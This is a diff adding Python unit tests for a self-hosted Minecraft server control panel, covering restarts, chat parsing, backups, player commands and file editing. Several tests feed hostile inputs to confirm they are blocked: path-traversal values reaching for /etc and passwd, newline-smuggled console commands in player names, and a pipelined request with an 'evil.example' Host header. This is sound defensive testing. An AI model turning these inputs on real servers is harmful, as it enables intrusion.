+        self.assertEqual(self.restarts(), [])
+        self.put("backup", "activating")
+        self.game.online = 0
+        time.sleep(0.7)
+        self.assertEqual(self.restarts(), [])  # not during a backup
+        self.put("backup", "inactive")
+        self.wait_for(self.restarts)
+        time.sleep(0.5)
+        self.assertEqual((waiting(), len(self.restarts())), (None, 1))  # only once
+        # Called off, or restarted in another way
+        self.game.online = 1
+        self.ask("/api/minecraft/whenempty", {"on": True})
+        self.assertEqual(self.ask("/api/minecraft/whenempty", {"on": False})[0], 200)
+        self.assertIsNone(waiting())
+        self.ask("/api/minecraft/whenempty", {"on": True})
+        self.put("since", "12345")
+        self.assertIsNone(waiting())
+        self.game.online = 0
+        time.sleep(0.7)
+        self.assertEqual(len(self.restarts()), 1)
+        self.put("active", "inactive")
+        self.assertEqual(self.ask("/api/minecraft/whenempty", {"on": True})[0], 409)
+
+    def test_chat(self):
+        read = panel.read_chat
+        self.assertEqual(read("<Some_1> hi <b>you</b>"), {"who": "Some_1", "text": "hi <b>you</b>", "kind": "says"})
+        self.assertEqual(read("[Not Secure] <Some_1> [Rcon] hi"), {"who": "Some_1", "text": "[Rcon] hi", "kind": "says"})
+        self.assertEqual(read("* Some_1 waves"), {"who": "Some_1", "text": "waves", "kind": "does"})
+        self.assertEqual(read("[Not Secure] [Rcon] hello all"), {"who": "", "text": "hello all", "kind": "server"})
+        self.assertEqual(read("System chat: Some_1 left the game"), {"who": "", "text": "Some_1 left the game"})
+        for line in ("System chat: [Rcon: Saved the game]", "[STDOUT]: [ScalableLux] Lighting", "[Rcon] hm", "Done (7.8s)!", "<init> ", "Some_1 lost connection"):
+            self.assertIsNone(read(line), line)
+
+        def line(second, text):
+            return json.dumps({"__CURSOR": f"s=1;i={second}", "__REALTIME_TIMESTAMP": str(second * 10**6), "MESSAGE": f"[12:00:00] [Server thread/INFO]: {text}"}) + "\n"
+        self.put("journal", line(50, "Done") + line(60, "<Some_1> new"))
+        self.put("chat", line(10, "<Some_1> old") + line(20, "<Some_1> later") + line(60, "<Some_1> new"))
+        self.sign_in()
+        s = self.ask("/api/state")[1]
+        self.assertEqual([x["chat"]["text"] for x in s["chat"]], ["old", "later"])  # each one once, in order
+        self.assertEqual([x.get("chat", {}).get("text") for x in s["log"]["lines"]], [None, "new"])
+        self.assertEqual(s["log"]["cursor"], "s=1;i=60")
+        self.assertEqual(self.ask("/api/state?cursor=s=1;i=60")[1]["chat"], [])
+        # What the panel said itself
+        def mine(second, text):
+            return json.dumps({"__CURSOR": f"s=1;i={second}", "__REALTIME_TIMESTAMP": str(second * 10**6), "_SYSTEMD_UNIT": "classypanel.service", "MESSAGE": text}) + "\n"
+        self.put("journal", mine(50, "said minecraft: hi") + mine(51, "said zomboid: no") + mine(52, "sign-in failed") + line(53, "said minecraft: fake"))
+        tell = json.dumps({"__CURSOR": "s=1;i=55", "__REALTIME_TIMESTAMP": "55", "SYSLOG_IDENTIFIER": "mc-tell", "MESSAGE": "[Server] bye"})
+        lines = self.ask("/api/state")[1]["log"]["lines"]
+        self.assertEqual(panel.read_line(tell, {"id": "minecraft"})["chat"], {"who": "", "text": "bye", "kind": "server"})
+        self.assertEqual([(x["text"], x.get("chat")) for x in lines], [("[Server] hi", {"who": "", "text": "hi", "kind": "server"}), ("said minecraft: fake", None)])
+        self.assertEqual(self.ask("/api/minecraft/command", {"command": "/say h\u00e9 \"you\" @a"}), (200, {"reply": ""}))
+        what, who, text = self.game.commands[-1].split(" ", 2)
+        self.assertEqual((what, who, json.loads(text)), ("tellraw", "@a", [{"text": "[Server]", "color": "#FF8A2A"}, {"text": ' h\u00e9 "you" @a', "color": "white"}]))
+        self.game.online = 0
+        self.assertEqual(self.ask("/api/minecraft/command", {"command": "say hi"})[0], 409)
+        for text in ("<a> b", "* a b", "[Not Secure] [Rcon] b", "System chat: a left the game"):
+            self.assertRegex("[12:00:00] [Server thread/INFO]: " + text, panel.CHAT_SEARCH)
+
+    def test_events(self):
+        self.assertEqual(self.ask("/api/minecraft/events")[0], 401)
+        self.sign_in()
+
+        def line(text, **more):
+            return json.dumps({"__REALTIME_TIMESTAMP": "5000000", "MESSAGE": text, **more}) + "\n"
+        mine, boss = {"_SYSTEMD_UNIT": "classypanel.service"}, {"_PID": "1", "UNIT": "minecraft.service"}
+        self.put("chat", line("Started minecraft.service - Minecraft Server.", **boss) + line("minecraft.service: Failed with result 'exit-code'.", **boss) +
+                 line("did minecraft: banned Some_1", **mine) + line("did zomboid: no", **mine) + line("failed all: someone typed a wrong password", **mine) +
+                 line("OK: server-2026-01-02-12-00.tar.gz (3.2G, 104s)", SYSLOG_IDENTIFIER="mc-backup") + line("ERROR: no space", SYSLOG_IDENTIFIER="mc-backup") +
+                 line("OK: restored server-2026-01-02-12-00.tar.gz. The world", SYSLOG_IDENTIFIER="mc-restore") + line("Unpacking", SYSLOG_IDENTIFIER="mc-check") + "rubbish\n")
+        status, reply = self.ask("/api/minecraft/events")
+        self.assertEqual([(e["text"], e["bad"]) for e in reply["events"]][::-1], [
+            ("the server started", False), ("the server crashed", True), ("banned Some_1", False), ("someone typed a wrong password", True),
+            ("backup made, 3.2 gb", False), ("the backup failed: no space", True), ("an earlier backup was put back, from 2026-01-02, 12:00", False)])
+        with open(os.path.join(self.dir, "calls")) as f:
+            self.assertIn("--reverse", f.read())
+        self.assertEqual((panel.because("Updating server…"), panel.because("a new mod")), ("Updating server…", "Reason: a new mod."))
+        self.assertEqual(panel.changed({"pending": [{"do": "remove", "file": "a-1.jar", "replaced": "a-2.jar"}, {"do": "add", "file": "a-2.jar"}, {"do": "off", "file": "b.jar"}], "next": None}),
+                         "added a-2.jar, turned off b.jar")
+
+    def test_deskpc_copy(self):
+        self.sign_in()
+        backups = self.ask("/api/state")[1]["backups"]
+        self.assertEqual((backups["copy"], backups["copies"]), (None, []))  # no computer keeps copies
+        key = "ssh-ed25519 " + "A" * 68
+        self.put("copy-keys", f"restrict {key} classypanel-backup\n")  # the first one, from before it had a name
+        line = lambda when, text: json.dumps({"__REALTIME_TIMESTAMP": str(when * 1000), "MESSAGE": text})
+        ok = line(5000, "OK: deskpc has a verified copy of server-2026-12-20-12-00.tar.gz (2 kept)")
+        old = line(4000, "OK: the other computer has a verified copy of server-2026-12-19-12-00.tar.gz (1 kept)")  # before 1.29.0
+        bad = line(9000, "ERROR: deskpc could not make or verify a copy. See log.txt there.")
+        for lines, wanted in ((ok, {"time": 5000, "failed": False}), (ok + "\n" + bad, {"time": 5000, "failed": True}),
+                              (bad + "\n" + ok, {"time": 5000, "failed": False}), (bad, {"time": None, "failed": True}), (old, {"time": 4000, "failed": False})):
+            self.put("copies", lines)
+            backups = self.ask("/api/state")[1]["backups"]
+            self.assertEqual((backups["copy"], backups["copy_to"]), (wanted, "deskpc"))
+        self.put("copy-keys", f"restrict {key} deskpc-backup\n")  # the very first PC script's name, before install.sh renames it
+        self.put("copies", line(6000, "OK: deskpc-backup has a verified copy of server-2026-12-21-12-00.tar.gz (3 kept)"))
+        self.assertEqual([(c["name"], c["time"]) for c in self.ask("/api/state")[1]["backups"]["copies"]], [("deskpc", 6000)])
+        self.put("copy-keys", f"restrict {key} deskpc\nrestrict ssh-ed25519 {'B' * 68} macbook\n")
+        self.put("copies", ok + "\n" + line(6000, "OK: macbook has a verified copy of server-2026-12-20-12-00.tar.gz (3 kept)"))
+        backups = self.ask("/api/state")[1]["backups"]
+        self.assertEqual([(c["name"], c["time"], c["kept"]) for c in backups["copies"]], [("deskpc", 5000, 2), ("macbook", 6000, 3)])
+        self.assertEqual(backups["copy_to"], "deskpc")  # the one furthest behind
+
+
+    def test_other_states(self):
+        self.sign_in()
+        for active, shown in (("inactive", "offline"), ("failed", "crashed"), ("deactivating", "stopping")):
+            self.put("active", active)
+            self.assertEqual(self.ask("/api/state")[1]["status"], shown)
+        self.put("lastbackup", "ERROR: it broke")
+        self.assertEqual(self.ask("/api/state")[1]["backups"]["problem"], "ERROR: it broke")
+
+    def test_stop_and_restart_with_people_on(self):
+        self.sign_in()
+        self.assertEqual(self.ask("/api/minecraft/stop", {"why": "x" * 101})[0], 400)
+        self.assertEqual(self.ask("/api/minecraft/stop", {"why": "a\nb"})[0], 400)
+        self.assertEqual(self.ask("/api/minecraft/command", {"command": "/stop"})[0], 409)
+        self.assertEqual(self.game.commands, [])
+        for action, steps, why, said in (("restart", ["warning", "restart", "starting"], "a {new} mod.", "Reason: a {new} mod."), ("stop", ["warning", "stop"], "", "Stopping server…"),
+                                           ("stop", ["warning", "stop"], "Updating server...", "Updating server…")):
+            self.assertEqual(self.ask(f"/api/minecraft/{action}", {"why": why})[0], 200)
+            for _ in range(100):
+                job = self.ask("/api/state")[1]["job"]
+                if job["step"] in ("done", "failed"):
+                    break
+                time.sleep(0.05)
+            self.assertEqual((job["step"], [s["id"] for s in job["steps"]]), ("done", steps), job)
+            self.assertTrue(any(f'oakcraft {"restarts" if action == "restart" else "closes"} in 0.02 seconds. The world is saved first' in c and f'{said} oakcraft ' in c for c in self.game.commands), self.game.commands)
+            self.assertTrue(os.path.exists(os.path.join(self.dir, "warned")))  # so mc-save.sh doesn't do it again
+            with open(os.path.join(self.dir, "notice")) as f:
+                self.assertIn("is restarting. Reason: a {new} mod. Try again in a minute." if action == "restart" else "is off for now", f.read())
+
+    def test_cancel_a_countdown(self):
+        self.stop()
+        with open(os.path.join(self.dir, "config")) as f:
+            config = json.load(f)
+        config["servers"][0]["countdown"] = [9, 5]
+        self.put("config", json.dumps(config))
+        self.launch()
+        self.sign_in()
+        self.assertEqual(self.ask("/api/minecraft/cancel", {})[0], 409)  # nothing to cancel
+        for action in ("stop", "restart"):
+            self.put("calls", "")
+            self.ask(f"/api/minecraft/{action}", {})
+            self.assertEqual(self.ask("/api/state")[1]["job"]["step"], "warning")
+            for _ in range(50):
+                if self.ask("/api/minecraft/cancel", {})[0] == 200:
+                    break
+                time.sleep(0.02)
+            for _ in range(50):
+                job = self.ask("/api/state")[1]["job"]
+                if "ended" in job:
+                    break
+                time.sleep(0.05)
+            self.assertEqual((job["step"], job["cancelled"]), ("done", True))
+            self.assertIn("stays online", self.game.commands[-1])
+            with open(os.path.join(self.dir, "calls")) as f:
+                self.assertNotIn(action + " minecraft.service", f.read())
+        self.assertEqual(self.ask("/api/minecraft/cancel", {})[0], 409)
+
+    def test_player_commands(self):
+        self.sign_in()
+        for what, command in (("kick", "kick Some_1"), ("ban", "ban Some_1"), ("unban", "pardon Some_1"), ("op", "op Some_1"), ("deop", "deop Some_1"),
+                              ("allow", "whitelist add Some_1"), ("disallow", "whitelist remove Some_1"), ("whitelist-on", "whitelist on")):
+            self.assertEqual(self.ask("/api/minecraft/player", {"do": what, "name": "Some_1"})[0], 200)
+            self.assertEqual(self.game.commands[-1], command)
+        count = len(self.game.commands)
+        for name in ("@a", "a b", "", None, "x" * 17, "a\nstop", ["a"]):
+            self.assertEqual(self.ask("/api/minecraft/player", {"do": "ban", "name": name})[0], 400)
+        for what in ("stop", None, ["kick"]):
+            self.assertIn(self.ask("/api/minecraft/player", {"do": what, "name": "a"})[0], (404, 400))
+        self.assertEqual(len(self.game.commands), count)
+        for body in ({"do": "forget", "name": "@a", "id": "a" * 32}, {"do": "forget", "name": "Some_1", "id": "x"}, {"do": "forget", "name": "Some_1"}):
+            self.assertEqual(self.ask("/api/minecraft/player", body)[0], 400)
+        self.assertEqual(len(self.game.commands), count)
+        self.assertEqual(self.ask("/api/minecraft/player", {"do": "forget", "name": "Some_1", "id": "a" * 32})[0], 200)
+        self.assertEqual(self.game.commands[-2:], ["deop Some_1", "whitelist remove Some_1"])
+
+    def test_buttons(self):
+        self.game.online = 0
+        self.sign_in()
+        for action in ("start", "stop", "restart", "backup"):
+            self.assertEqual(self.ask(f"/api/minecraft/{action}", {})[0], 200)
+        self.assertEqual(self.ask("/api/minecraft/restore", {"backup": "2026-12-18-12-00"})[0], 200)
+        for bad in ("2026-12-18-11-00", "../../etc", "", None):
+            self.assertEqual(self.ask("/api/minecraft/restore", {"backup": bad})[0], 404)
+        prefix = "--no-ask-password --no-block "
+        self.assertEqual(self.calls(), [prefix + c for c in (
+            "start minecraft.service", "stop minecraft.service", "restart minecraft.service",
+            "start minecraft-backup.service", "start minecraft-restore@2026-12-18-12-00.service")])
+
+    def test_nothing_runs_during_a_restore(self):
+        self.sign_in()
+        self.put("restoring", "minecraft-restore@x.service")
+        for action in ("start", "stop", "backup", "restore", "delete"):
+            self.assertEqual(self.ask(f"/api/minecraft/{action}", {"backup": "2026-12-18-12-00"})[0], 409)
+        self.assertEqual(self.ask("/api/state")[1]["status"], "restoring")
+        self.assertEqual(self.calls(), [])
+
+    def test_no_restore_during_a_backup(self):
+        self.sign_in()
+        self.put("backup", "activating")
+        self.assertEqual(self.ask("/api/minecraft/restore", {"backup": "2026-12-18-12-00"})[0], 409)
+
+    def test_no_stop_during_a_backup(self):
+        self.sign_in()
+        self.put("backup", "activating")
+        for action in ("stop", "restart"):
+            self.assertEqual(self.ask(f"/api/minecraft/{action}", {})[0], 409)
+        self.assertEqual(self.calls(), [])
+
+    def test_one_missed_answer_does_not_skip_the_countdown(self):
+        self.sign_in()
+        self.game.silent = 1
+        self.assertEqual(self.ask("/api/minecraft/stop", {})[0], 200)
+        self.assertEqual(self.ask("/api/state")[1]["job"]["steps"][0]["id"], "warning")
+        self.assertEqual(self.calls(), [])  # not stopped at once
+
+    def test_a_server_that_hangs_can_be_stopped(self):
+        self.sign_in()
+        self.game.silent = 99
+        self.assertEqual(self.ask("/api/state")[1]["status"], "not answering")
+        self.assertEqual(self.ask("/api/minecraft/stop", {})[0], 200)
+        self.assertEqual(self.calls(), ["--no-ask-password --no-block stop minecraft.service"])
+
+    def test_delete_a_backup(self):
+        self.sign_in()
+        def delete(ident):
+            return self.ask("/api/minecraft/delete", {"backup": ident})[0]
+        def started():
+            with open(os.path.join(self.dir, "calls")) as f:
+                return [c for c in f.read().splitlines() if "minecraft-delete" in c]
+        for wrong in ("2026-12-18-12-01", "../x", "", "2026-12-18-12-00.service"):
+            self.assertEqual(delete(wrong), 404)
+        self.put("backup", "activating")
+        self.assertEqual(delete("2026-12-18-12-00"), 409)
+        self.put("backup", "inactive")
+        self.assertEqual(started(), [])
+        self.assertEqual(delete("2026-12-18-12-00"), 200)
+        self.assertEqual(started(), ["--no-ask-password start minecraft-delete@2026-12-18-12-00.service"])
+        self.put("list", "server-2026-12-18-12-00.tar.gz 200\n")
+        self.assertEqual(delete("2026-12-18-12-00"), 409)  # the last one stays
+        self.assertEqual(len(started()), 1)
+
+    def test_a_refresh_asks_little(self):
+        self.stop()
+        with open(os.path.join(self.dir, "config")) as f:
+            config = json.load(f)
+        config["servers"][0]["log_seconds"] = 60
+        self.put("config", json.dumps(config))
+        self.launch()
+        self.sign_in()
+        self.ask("/api/state")
+        self.put("calls", "")
+        self.ask("/api/state?cursor=s=1;i=1")
+        with open(os.path.join(self.dir, "calls")) as f:
+            self.assertEqual(len(f.read().splitlines()), 2)  # one for systemd, one for the console
+        self.put("backup", "activating")  # a backup starts, so the logs are read again
+        self.put("lastbackup", "ERROR: it broke")
+        state = self.ask("/api/state")[1]["backups"]
+        self.assertEqual((state["running"], state["problem"]), (True, "ERROR: it broke"))
+
+    def test_a_job_cut_off_by_a_panel_restart(self):
+        self.sign_in()
+        self.assertIsNone(self.ask("/api/state")[1]["job"])
+        self.stop()
+        self.put("busy-minecraft", "")  # left behind, because the panel stopped in the middle
+        self.launch()
+        job = self.ask("/api/state")[1]["job"]
+        self.assertEqual((job["step"], "restarted halfway" in job["error"]), ("failed", True))
+        self.assertFalse(os.path.exists(os.path.join(self.dir, "busy-minecraft")))
+        self.assertEqual(self.ask("/api/minecraft/stop", {})[0], 200)  # and nothing is stuck
+        self.assertTrue(os.path.exists(os.path.join(self.dir, "busy-minecraft")))
+        for _ in range(100):
+            job = self.ask("/api/state")[1]["job"]
+            if "ended" in job:
+                break
+            time.sleep(0.05)
+        self.assertEqual(job["step"], "done")
+        self.assertFalse(os.path.exists(os.path.join(self.dir, "busy-minecraft")))
+
+    def test_the_browser_keeps_files_until_they_change(self):
+        self.assertEqual(self.ask("/app.js")[0], 200)
+        tag = self.headers["ETag"]
+        self.assertEqual(self.ask("/app.js", headers={"If-None-Match": "W/" + tag}), (304, b""))
+        self.assertEqual(self.ask("/app.js", headers={"If-None-Match": '"other"'})[0], 200)
+        self.assertEqual(self.ask("/api/state")[0], 401)
+        self.assertEqual(self.headers["Cache-Control"], "no-store")
+
+    def test_answers_come_right_away_and_small(self):
+        self.sign_in()
+        conn = http.client.HTTPConnection("127.0.0.1", self.port, timeout=10)
+        self.addCleanup(conn.close)
+
+        def get(path, **headers):
+            conn.request("GET", path, headers={"Cookie": self.cookie, **headers})
+            r = conn.getresponse()
+            return r, r.read()
+        took = []
+        for _ in range(9):
+            began = time.perf_counter()
+            self.assertEqual(get("/api/nothing")[0].status, 404)
+            took.append(time.perf_counter() - began)
+        self.assertLess(sorted(took)[4], 0.025)  # it was 0.04 while the body waited for the head to be confirmed
+        for path in ("/", "/app.js", "/style.css", "/patch-notes.md"):
+            whole, packed = get(path), get(path, **{"Accept-Encoding": "gzip, br"})
+            self.assertEqual((whole[0].headers["Content-Encoding"], packed[0].headers["Content-Encoding"]), (None, "gzip"))
+            self.assertEqual((gzip.decompress(packed[1]), packed[0].headers["ETag"]), (whole[1], whole[0].headers["ETag"]))
+            self.assertLess(len(packed[1]), len(whole[1]) / 2)
+        self.assertIsNone(get("/app.js", **{"Accept-Encoding": "gzip;q=0, br"})[0].headers["Content-Encoding"])
+        self.assertIsNone(get("/inter.woff2", **{"Accept-Encoding": "gzip"})[0].headers["Content-Encoding"])  # it's small already
+        line = {"__CURSOR": "s=1;i=1", "__REALTIME_TIMESTAMP": "1797616895093177", "MESSAGE": "x" * 3000}
+        self.put("journal", "\n".join([json.dumps(line)] * 3))
+        r, data = get("/api/state", **{"Accept-Encoding": "gzip"})
+        self.assertEqual((r.headers["Content-Encoding"], len(json.loads(gzip.decompress(data))["log"]["lines"])), ("gzip", 3))
+
+    def test_a_refused_question_cannot_spoil_the_next(self):
+        with socket.create_connection(("127.0.0.1", self.port), timeout=10) as sock:
+            inside = b"GET / HTTP/1.1\r\nHost: localhost:%d\r\n\r\n" % self.port
+            sock.sendall(b"POST /api/login HTTP/1.1\r\nHost: evil.example\r\nContent-Length: %d\r\n\r\n" % len(inside))
+            answer = sock.recv(65536)
+            while b'"unknown host"' not in answer:
+                answer += sock.recv(65536)
+            self.assertIn(b"Connection: close", answer)
+            try:
+                sock.sendall(inside)
+                self.assertEqual(sock.recv(65536), b"")  # the rest isn't taken for a new question
+            except ConnectionError:
+                pass
+
+    def test_a_full_disk_does_not_keep_you_out(self):
+        for name in ("sessions.json.new", "locks.json.new"):
+            os.mkdir(os.path.join(self.dir, name))  # so nothing can be written there
+        self.sign_in()
+        self.assertEqual(self.ask("/api/minecraft/lock", {"key": "difficulty", "on": False}), (200, {"locked": ["gamemode"]}))
+        self.assertEqual(self.ask("/api/state")[0], 200)
+
+    def test_patch_notes(self):
+        self.sign_in()
+        heads = [line for line in self.ask("/patch-notes.md")[1].decode().splitlines() if line.startswith("## ")]
+        found = [re.fullmatch(r"## (\d+\.\d+\.\d+): .+ \((\d{4}-\d\d-\d\d)\)", h) for h in heads]
+        self.assertTrue(all(found), heads)  # the page reads them in this shape
+        order = [([int(n) for n in m[1].split(".")], m[2]) for m in found]
+        self.assertEqual(order, sorted(order, reverse=True))
+        self.assertEqual(len(order), len({m[1] for m in found}))
+        self.assertEqual(self.ask("/api/state")[1]["version"], found[0][1])
+
+    def test_console(self):
+        self.sign_in()
+        self.assertEqual(self.ask("/api/minecraft/command", {"command": "/list"})[1]["reply"], "There are 1 players")
+        self.assertEqual(self.ask("/api/minecraft/command", {"command": "long"})[1]["reply"], "x" * 4096 + "y" * 10)
+        for bad in ("", "a\nb", 5, None):
+            self.assertEqual(self.ask("/api/minecraft/command", {"command": bad})[0], 400)
+        self.assertEqual(self.game.commands, ["list", "long"])
+        self.put("minecraft-rcon", "wrong")
+        self.assertEqual(self.ask("/api/minecraft/command", {"command": "list"})[0], 502)
+        self.assertEqual(self.ask("/api/zomboid/start", {})[0], 409)
+
+    def test_about(self):
+        """What other apps can count on: API.md lists what there is, and each server says what it can do."""
+        self.assertEqual(self.ask("/api/about")[0], 401)
+        with open(os.path.join(ROOT, "API.md")) as f:
+            listed = re.findall(r"^\| `(GET|POST) (/api/[^`]+)`", f.read(), re.M)
+        self.assertGreater(len(listed), 20)
+        for kind, path in listed:  # all of them exist, and need a sign-in
+            path = path.replace("UUID", "a" * 32).replace("ID", "minecraft").replace("=CURSOR", "=s")
+            if path not in ("/api/login", "/api/logout", "/api/join", "/api/pair"):  # join and pair are ways to sign in
+                self.assertEqual(self.ask(path, {} if kind == "POST" else None)[0], 401, path)
+        self.sign_in()
+        about = self.ask("/api/about")[1]
+        self.assertEqual((about["api"], about["name"], about["version"]), (1, "homebase", panel.version()))
+        minecraft, zomboid = about["servers"]
+        self.assertEqual((minecraft["game"], zomboid["installed"], zomboid["can"]), ("minecraft", False, []))
+        self.assertLessEqual({"power", "count", "console", "chat", "rules", "players", "files", "updates", "backups", "restore"}, set(minecraft["can"]))
+        self.assertEqual(self.ask("/api/state")[1]["can"], minecraft["can"])
+        add_clients(self.dir)
+        for kind, path in listed:
+            if kind == "GET" and "skin" not in path:
+                self.assertEqual(self.ask(path.replace("ID", "minecraft").replace("&cursor=CURSOR", ""))[0], 200, path)
+
+    def test_scripts_can_start(self):
+        for name in ("app.js", "sw.js", "suggest.js", "logo.js"):
+            with open(os.path.join(ROOT, "app/static", name)) as f:
+                self.assertEqual(named_twice(f.read()), [], name)
+        self.assertEqual(named_twice("const a = 1;\nfunction b() { let a = /[{]/; }\nlet c, { d, e: b } = f(1, 2), a;"), ["b", "a"])
+        self.assertEqual(named_twice("x((a, b) => { const c = 1; let b; }); function d(e) { if (e) { let e; } const e = 2; }"), ["b", "e"])
+
+    @unittest.skipUnless(shutil.which("node"), "node isn't installed")
+    @unittest.skipUnless(os.path.exists(os.path.join(ROOT, "tests/lists/names.js")), "no console lists: python3 app/lists.py make 26.4 tests/lists")
+    def test_page_opens(self):
+        for phone in ([], ["iphone"], ["android"]):
+            result = subprocess.run(["node", os.path.join(ROOT, "tests/page.js"), *phone], capture_output=True, text=True, timeout=60)
+            self.assertEqual((result.returncode, result.stdout), (0, "ok\n"), result.stderr)
+
+    def test_page(self):
+        for path in panel.FILES:
+            self.assertEqual(self.ask(path)[0], 200)
+        with open(os.path.join(ROOT, "app/static/index.html")) as f:
+            ids = set(re.findall(r'id="(\w+)"', f.read()))
+        with open(os.path.join(ROOT, "app/static/app.js")) as f:
+            used = set(re.findall(r"\$\('(\w+)'\)", f.read()))
+        self.assertEqual(used - ids, set())
+
+
+class FilesTest(PanelTest):
+    """The files page: the real panel talking to the real helper, on a made-up server folder."""
+
+    def setUp(self):
+        self.base = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, self.base)
+        for folder in ("mods", "config/deep", "myworld/region", "logs"):
+            os.makedirs(f"{self.base}/server/{folder}")
+        self.file("server.properties", "motd=hi\nrcon.password=SECRET\nlevel-name=myworld\nenable-rcon=true\n")
+        self.file("config/a.json", '{"x": 1}')
+        self.file("config/b.toml", "x = 1\n")
+        self.file("myworld/level.dat", "x")
+        self.file("myworld/paper.yml", "x")
+        self.file("start.sh", "x")
+        os.symlink("/etc", f"{self.base}/server/config/etc")
+        self.file(LAUNCHER, "old launcher")
+        os.makedirs(f"{self.base}/jdk/bin")
+        with open(f"{self.base}/jdk/release", "w") as f:
+            f.write('JAVA_VERSION="25.0.1"\n')
+        with open(f"{self.base}/jdk/bin/java", "w") as f:
+            f.write(FAKE_JAVA)
+        os.chmod(f"{self.base}/jdk/bin/java", 0o755)
+        with open(f"{self.base}/command", "w") as f:
+            f.write(f"{self.base}/jdk/bin/java -Xmx5G -jar {LAUNCHER} nogui\n")
+        self.file("mods/lithium-1.jar", self.mod("lithium", "1"))
+        self.file("mods/spark.jar", self.mod("spark", "1"))
+        os.makedirs(f"{self.base}/panel-files/incoming/1.packs")  # left by an upload that was cut short
+        super().setUp()
+        sock = os.path.join(self.dir, "files.sock")
+        env = {"PATH": "/usr/bin:/bin", "MC_BASE": self.base, "FILES_SOCKET": sock, "MIN_FREE": "0", "MC_COMMAND": f"{self.base}/command", "TEST_TICKS": "0"}
+        self.helper_env = env
+        helper = subprocess.Popen([sys.executable, "-I", f"{ROOT}/app/files.py"], env=env,
+                                  stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
+        self.addCleanup(helper.communicate)
+        self.addCleanup(helper.terminate)
+        self.assertEqual(helper.stdout.readline(), "ready\n")
+        self.sign_in()
+
+    def settings(self, config):
+        config["servers"][0]["files_socket"] = os.path.join(self.dir, "files.sock")
+
+    def file(self, path, data=None):
+        path = f"{self.base}/server/{path}"
+        if data is None:
+            with open(path) as f:
+                return f.read()
+        with open(path, "wb") as f:
+            f.write(data if isinstance(data, bytes) else data.encode())
+
+    def mod(self, ident, version, inside="fabric.mod.json", **more):
+        out = io.BytesIO()
+        with zipfile.ZipFile(out, "w") as z:
+            z.writestr(zipfile.ZipInfo(inside, (2026, 1, 1, 0, 0, 0)), json.dumps({"id": ident, "name": ident.title(), "version": version, **more}))
+        return out.getvalue()
+
+    def do(self, op, **request):
+        return self.ask("/api/minecraft/files", {"op": op, **request})
+
+    def send(self, kind, name, data, **headers):
+        conn = http.client.HTTPConnection("127.0.0.1", self.port, timeout=10)
+        conn.request("POST", "/api/minecraft/upload?" + urlencode({"kind": kind, "file": name}), data,
+                     {"Cookie": self.cookie, "X-Classypanel": "1", **headers})
+        r = conn.getresponse()
+        reply = json.loads(r.read())
+        conn.close()
+        return r.status, reply
+
+    def arm(self):
+        return panel.ask_helper(os.path.join(self.dir, "files.sock"), {"op": "arm"})
+
+    def apply(self):
+        self.arm()
+        return self.start()
+
+    def start(self):
+        """What systemd runs just before Minecraft starts, for any reason."""
+        return subprocess.run([sys.executable, "-I", f"{ROOT}/app/files.py", "apply"], env=self.helper_env,
+                              capture_output=True, text=True, check=True).stdout
+
+    def mods(self):
+        return sorted(os.listdir(f"{self.base}/server/mods"))
+
+    def test_off_limits(self):
+        for bad in ("..", "../backups", "/etc", "config/../..", "config/etc", "myworld", "mods", "logs", "config//deep"):
+            self.assertEqual(self.do("read", path=bad)[0], 403, bad)
+        for bad in ("config/etc/passwd", "myworld/paper.yml", "config/\0.json"):
+            self.assertEqual(self.do("read", path=bad)[0], 403, bad)
+        self.assertEqual(self.do("read", path="start.sh")[0], 404)
+
+    def test_edit_and_old_versions(self):
+        _, opened = self.do("read", path="config/a.json")
+        status, saved = self.do("write", path="config/a.json", text='{"x": 2}', mark=opened["mark"])
+        self.assertEqual((status, self.file("config/a.json"), len(saved["versions"])), (200, '{"x": 2}', 1))
+        old = self.do("read", path="config/a.json", version=saved["versions"][0])[1]
+        self.assertEqual((old["text"], old["mark"]), ('{"x": 1}', saved["mark"]))
+        self.assertEqual(self.do("write", path="config/a.json", text="{}", mark=opened["mark"])[0], 409)
+        self.assertEqual(self.do("write", path="config/a.json", text='{"x": ', mark=saved["mark"])[0], 422)
+        mark = self.do("read", path="config/b.toml")[1]["mark"]
+        self.assertEqual(self.do("write", path="config/b.toml", text="x = ", mark=mark)[0], 422)
+        self.assertEqual(self.file("config/a.json"), '{"x": 2}')
+
+    def test_backup_that_failed_its_test(self):
+        with unittest.mock.patch.object(panel, "last_problem", side_effect=[None, "ERROR: server-2026-12-01-00-00.tar.gz didn't pass its test.", "ERROR: no room"]):
+            self.assertEqual([panel.failed_test("x") for _ in range(3)], [None, "2026-12-01-00-00", "unknown"])
+
+    def test_settings_wait_for_a_restart(self):
+        waiting = lambda: self.ask("/api/state")[1]["unapplied"]  # noqa: E731
+
+        def save(text):
+            mark = self.do("read", path="server.properties")[1]["mark"]
+            self.assertEqual(self.do("write", path="server.properties", text=text, mark=mark)[0], 200)
+        self.assertEqual(waiting(), [])
+        save("motd=new\nlevel-name=myworld\nwhite-list=true\n")
+        self.assertEqual(waiting(), ["motd"])  # the whitelist works right away
+        save("motd=newer\nlevel-name=myworld\npvp=true\n")
+        self.assertEqual(waiting(), ["motd", "pvp"])
+        with open(os.path.join(self.dir, "unapplied.json")) as f:
+            self.assertNotIn("SECRET", f.read())
+        save("motd=hi\nlevel-name=myworld\n")  # back to what the game is using
+        self.assertEqual(waiting(), [])
+        save("motd=new\nlevel-name=myworld\n")
+        self.put("since", "12345")  # it restarted
+        self.assertEqual(waiting(), [])
+        self.put("active", "inactive")
+        save("motd=newest\nlevel-name=myworld\n")
+        self.assertEqual(waiting(), [])  # it's read at the next start anyway
+        self.put("active", "active")
+        self.assertEqual(waiting(), [])
+
+    def test_whitelist_switch_keeps_saved_settings(self):
+        mark = self.do("read", path="server.properties")[1]["mark"]
+        self.do("write", path="server.properties", text="motd=new\nlevel-name=myworld\nwhite-list=false\n", mark=mark)
+        # Minecraft writes back what it started with
+        self.game.then = lambda text: self.file("server.properties", "level-name=myworld\nmotd=hi\nrcon.password=SECRET\nenable-rcon=true\nwhite-list=true\n") if text == "whitelist on" else None
+        self.assertEqual(self.ask("/api/minecraft/command", {"command": "/whitelist on"})[0], 200)
+        self.assertEqual(self.file("server.properties"), "level-name=myworld\nmotd=new\nwhite-list=true\nrcon.password=SECRET\nenable-rcon=true\n")
+
+    def test_console_password_stays_hidden(self):
+        _, opened = self.do("read", path="server.properties")
+        self.assertNotIn("SECRET", json.dumps(opened))
+        self.assertEqual(opened["text"], "motd=hi\nlevel-name=myworld\n")
